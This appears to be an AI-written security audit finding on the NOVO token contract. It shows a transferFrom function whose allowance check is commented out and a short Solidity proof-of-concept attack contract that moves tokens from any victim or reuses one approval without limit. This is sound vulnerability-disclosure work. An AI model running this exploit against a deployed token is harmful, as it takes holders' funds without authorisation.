@@ -1,0 +1,89 @@
+Based on my analysis of the smart contracts, I found a critical access control vulnerability in the NOVO token contract.
+
+## Access Control Issue Found
+
+### 1. `transferFrom` - Missing Allowance Check and Decrease (CRITICAL)
+
+**Function:** `transferFrom` (NOVO contract)
+**Lines:** The `_approve` call that checks and decreases allowance is commented out
+
+```solidity
+function transferFrom(
+    address sender,
+    address recipient,
+    uint256 amount
+) public override returns (bool) {
+    // locked the NOVO of staking holders
+    uint256 lockedAmount = getLockedAmount(sender);
+    if (lockedAmount > 0) {
+        require(
+            (balanceOf(sender) - amount) >= lockedAmount,
+            "Your balance was locked"
+        );
+    }
+
+    _transfer(sender, recipient, amount);
+
+    // _approve(
+    //     sender,
+    //     _msgSender(),
+    //     _allowances[sender][_msgSender()].sub(
+    //         amount,
+    //         "BEP20: transfer amount exceeds allowance"
+    //     )
+    // );
+    // ^^^ THIS IS COMMENTED OUT - ALLOWANCE IS NEVER CHECKED OR DECREASED
+
+    if (recipient == address(uniswapV2Router)) {
+        uint256 rewards = _novoNFT.getReward(sender);
+        if (rewards > 0) {
+            _transfer(_stakingPoolAddress, sender, rewards);
+        }
+    }
+
+    return true;
+}
+```
+
+**Reason:** The `transferFrom` function has two critical issues:
+1. **No allowance check**: There is no verification that `msg.sender` has been approved by `sender` to spend `amount` tokens. The standard ERC20 pattern requires checking `_allowances[sender][msg.sender] >= amount` before allowing the transfer.
+2. **No allowance decrease**: The `_approve` call that would decrease the spender's allowance after a successful transfer is commented out. This means even if allowance was somehow checked elsewhere, an approved spender could spend the same allowance unlimited times.
+
+This allows any address to call `transferFrom(victim, attacker, amount)` and successfully transfer tokens from the victim to the attacker without ever having been granted allowance, completely breaking the ERC20 approval mechanism.
+
+**Proof of Concept:**
+```javascript
+// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.0;
+
+import "./NOVO.sol";
+
+contract Attack {
+    NOVO public novoToken;
+    
+    constructor(address _novoToken) {
+        novoToken = NOVO(_novoToken);
+    }
+    
+    // Anyone can call this to steal tokens from any victim
+    // No prior approval needed due to missing allowance check
+    function stealTokens(address victim, uint256 amount) external {
+        // This will succeed even though the attacker was never approved
+        // because transferFrom doesn't check allowance
+        novoToken.transferFrom(victim, msg.sender, amount);
+    }
+    
+    // Even with a legitimate approval, the allowance is never decreased
+    // so the spender can spend the same amount unlimited times
+    function exploitInfiniteAllowance(address owner, uint256 amount) external {
+        // Assume owner approved this contract for `amount`
+        // First transfer succeeds
+        novoToken.transferFrom(owner, msg.sender, amount);
+        // Second transfer also succeeds - allowance was never decreased!
+        novoToken.transferFrom(owner, msg.sender, amount);
+        // This can continue until owner's balance is depleted
+    }
+}
+```
+
+**Impact:** Critical - Any user's NOVO tokens can be transferred by any other address without authorization, completely breaking the token's security model.
